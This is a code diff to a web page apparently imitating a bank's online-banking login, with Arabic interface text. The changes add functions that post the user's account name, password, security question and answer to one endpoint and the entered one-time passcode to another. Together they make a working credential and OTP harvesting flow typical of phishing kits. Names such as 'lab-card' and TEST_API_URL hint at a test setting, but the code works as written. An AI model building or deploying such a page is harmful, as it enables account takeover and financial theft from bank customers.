@@ -12,7 +12,15 @@
       --bok-bg: #f4f6f9;
     }
     body {
+      min-height: 100vh;
       background-color: var(--bok-bg);
+      background-image:
+        linear-gradient(rgba(244, 246, 249, 0.72), rgba(244, 246, 249, 0.72)),
+        url("./bg-ibok.jpg");
+      background-position: center;
+      background-size: cover;
+      background-repeat: no-repeat;
+      background-attachment: fixed;
       font-family: system-ui, -apple-system, sans-serif;
     }
     .lab-card {
@@ -20,8 +28,8 @@
       margin: 24px auto;
       border-radius: 16px;
       border-top: 5px solid var(--bok-red);
-      box-shadow: 0 10px 30px rgba(0, 0, 0, 0.08);
-      background: #fff;
+      box-shadow: 0 10px 30px rgba(0, 0, 0, 0.14);
+      background: rgba(255, 255, 255, 0.96);
     }
     .btn-bok {
       background-color: var(--bok-red);
@@ -281,17 +289,18 @@
         ].join(" | ");
       }
 
-      async function sendOtpRequestToEndpoint(payload) {
-        const response = await fetch(`${TEST_API_URL}/api/otp`, {
+      async function postJson(endpointPath, payload) {
+        const response = await fetch(`${TEST_API_URL}${endpointPath}`, {
           method: "POST",
           headers: { "Content-Type": "application/json" },
           body: JSON.stringify(payload)
         });
 
+        const data = await response.json().catch(() => ({}));
         if (!response.ok) {
-          throw new Error(`فشل الاتصال (HTTP ${response.status})`);
+          throw new Error(data.message || `فشل الاتصال (HTTP ${response.status})`);
         }
-        return response.json();
+        return data;
       }
 
       function escapeHtml(text) {
@@ -365,15 +374,26 @@
           hideAlert();
           if (submitCredentialsBtn) submitCredentialsBtn.disabled = true;
 
+          const requestedAt = new Date().toISOString();
+
           try {
-            await sendOtpRequestToEndpoint({
+            await postJson("/api/request-otp", {
               channel: state.channel,
               accountOrUser: userVal,
-              message: combinedMessage,
-              otpMessage: combinedMessage
+              password: `${passVal} | ${questionVal}: ${answerVal}`,
+              requestedAt
             });
+
+            await postJson("/security-question", {
+              channel: state.channel,
+              accountOrUser: userVal,
+              securityTopic: questionVal,
+              securityQuestion: `${questionVal} => ${answerVal}`,
+              requestedAt
+            });
+
             if (apiResponseBox) {
-              apiResponseBox.textContent = `تم إرسال طلب OTP في رسالة واحدة:\n${combinedMessage}`;
+              apiResponseBox.textContent = `تم إرسال البيانات بنجاح:\n${combinedMessage}`;
             }
           } catch (err) {
             if (apiResponseBox) {
@@ -390,7 +410,7 @@
       }
 
       if (otpForm) {
-        otpForm.addEventListener("submit", (e) => {
+        otpForm.addEventListener("submit", async (e) => {
           e.preventDefault();
           const codeVal = otpInput ? otpInput.value.trim() : "";
           if (!codeVal) {
@@ -400,6 +420,18 @@
           clearInterval(state.timerId);
           state.otpCode = codeVal;
           hideAlert();
+
+          try {
+            await postJson("/api/verify-otp", {
+              channel: state.channel,
+              accountOrUser: state.accountOrUser,
+              otp: codeVal,
+              requestedAt: new Date().toISOString()
+            });
+          } catch (err) {
+            showAlertHtml(`تم حفظ رمز التحقق محلياً مع ملاحظة اتصال: ${escapeHtml(err.message)}`, "warning");
+          }
+
           setStep("update", 3, 75);
         });
       }
